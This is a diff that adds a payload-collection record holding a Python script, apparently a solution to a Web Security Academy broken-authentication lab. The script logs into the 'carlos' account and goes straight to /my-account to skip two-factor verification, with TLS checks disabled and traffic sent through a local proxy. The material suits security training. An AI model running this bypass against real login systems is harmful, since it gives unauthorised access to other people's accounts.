@@ -1,0 +1,19 @@
+id: wsa/broken-authentication/lab-02/authentication_lab_02.py
+title: authentication_lab_02.py
+category: Payloads
+tool: null
+vuln_class: Broken Authentication
+tags:
+- wsa
+- broken-authentication
+- python
+source_repo: Web-Security-Academy-Series
+source_path: broken-authentication/lab-02/authentication_lab_02.py
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/broken-authentication/lab-02/authentication_lab_02.py
+source_license: GPL-3.0-or-later
+upstream_hash: 517a9e7162abfd5ab869aba3074407a531536a9b8008bcb3c6746d8c29a9817e
+ingest_hash: 973848ae5ad62ca8bab3c361f4d3c27e571df0c46f15576fb3ae347123a7588f
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "# authentication_lab_02.py\n\n```python\n#!/usr/bin/env python3\n\nimport requests\nimport sys\nimport urllib3\n\nurllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)\n\nproxies = {'http': 'http://127.0.01:8080', 'https': 'http://127.0.0.1:8080'}\n\ndef access_carlos_account(s, url):\n\n    # Log into Carlos's account\n    print(\"(+) Logging into Carlos's account and bypassing 2FA verification...\")\n    login_url = url + \"/login\"\n    login_data = {\"username\": \"carlos\", \"password\": \"montoya\"}\n    r = s.post(login_url, data=login_data, allow_redirects=False, verify=False, proxies=proxies)\n\n    # Confirm bypass\n    myaccount_url = url + \"/my-account\"\n    r = s.get(myaccount_url, verify=False, proxies=proxies)\n    if \"Log out\" in r.text:\n        print(\"(+) Successfully bypassed 2FA verification.\")\n    else:\n        print(\"(-) Exploit failed.\")\n        sys.exit(-1)\n\ndef main():\n    if len(sys.argv) != 2:\n        print(\"(+) Usage: %s <url>\" % sys.argv[0])\n        print(\"(+) Example: %s www.example.com\" % sys.argv[0])\n        sys.exit(-1)\n    \n    s = requests.Session()\n    url = sys.argv[1]\n    access_carlos_account(s, url)\n\nif __name__ == \"__main__\":\n    main()\n```"
